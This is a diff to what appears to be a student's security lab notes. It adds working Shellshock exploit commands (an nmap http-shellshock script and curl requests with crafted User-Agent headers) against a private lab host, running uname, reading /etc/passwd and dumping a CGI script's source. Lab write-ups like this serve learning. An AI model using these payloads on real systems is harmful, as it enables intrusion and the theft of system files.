@@ -16,5 +16,14 @@
 ## Vulnerability Detection
 
 ## Remote Code Execution
+- One command that I used to remotely execute commands is nmap. I used this command: ```sudo nmap -sV -p 80 --script http-shellshock --script-args uri=/cgi-bin/status,cmd="echo ; echo ; /bin/uname -s -r -v" 10.0.5.23```
+  - That command uses nmap arguments to remotely execute the ```uname``` command to retrieve the running kernel version.
+- One command that I used to remotely execute commands is curl. 
+- I used the command ```curl -H 'User-Agent: () { :; }; echo ; echo ; /bin/cat /etc/passwd' bash -s :'' http://10.0.5.23/cgi-bin/status```
+  - That command execute a chosen command, by exploiting the webserver. The command uses the ```cat``` command to output the contents of the /etc/passwd file
+- I also used this command: ```curl -H 'User-Agent: () { :; }; echo ; echo ; /bin/cat status' bash -s :'' http://10.0.5.23/cgi-bin/status```
+  - The command uses curl to navigate the files of 10.0.5.23 to use execute a chosen command, by exploiting the webserver. The command uses the ```cat``` command to output the code behind the status cgi
+
+
 
 
